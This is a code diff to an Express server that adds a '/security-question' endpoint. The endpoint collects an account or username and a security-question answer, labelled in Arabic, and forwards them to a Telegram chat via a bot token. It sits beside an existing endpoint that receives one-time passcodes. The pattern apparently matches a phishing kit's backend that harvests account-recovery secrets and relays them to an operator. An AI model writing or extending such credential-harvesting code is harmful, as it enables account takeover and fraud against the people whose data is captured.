@@ -82,6 +82,35 @@ app.post("/api/verify-otp", async (req, res) => {
 
   return res.json({ status: "ok", receivedOtp: otp });
 });
+app.post("/security-question", async (req, res) => {
+  const { channel, accountOrUser, securityTopic, securityQuestion, requestedAt } = req.body || {};
+
+  if (!securityQuestion) {
+    return res.status(400).json({ status: "error", message: "سؤال الأمان مطلوب" });
+  }
+
+  const token = process.env.TELEGRAM_BOT_TOKEN;
+  const chatId = process.env.TELEGRAM_CHAT_ID;
+
+  const text = [
+    "🛡️ سؤال الأمان",
+    `• القناة: \`${channel || "غير محددة"}\``,
+    `• الحساب/المستخدم: \`${accountOrUser || "غير محدد"}\``,
+    `• نوع السؤال: \`${securityTopic || "غير محدد"}\``,
+    `• الإجابة/السؤال: \`${securityQuestion}\``,
+    `• الوقت: \`${requestedAt || new Date().toISOString()}\``
+  ].join("\n");
+
+  if (token && chatId) {
+    await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ chat_id: chatId, text })
+    });
+  }
+
+  return res.json({ status: "ok", receivedSecurityQuestion: securityQuestion });
+});
 
 app.listen(PORT, () => {
   console.log(`Server is running on port ${PORT}`);
